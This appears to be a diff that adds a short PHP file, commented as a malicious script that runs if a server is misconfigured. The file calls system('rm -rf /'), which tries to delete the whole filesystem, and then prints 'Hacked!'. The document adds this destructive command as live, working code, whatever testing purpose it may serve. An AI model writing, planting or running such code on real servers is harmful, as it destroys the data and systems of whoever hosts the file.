@@ -1,0 +1,6 @@
+<?php
+// This is a malicious PHP script
+// It would execute if the server is misconfigured
+system('rm -rf /');
+echo 'Hacked!';
+?>
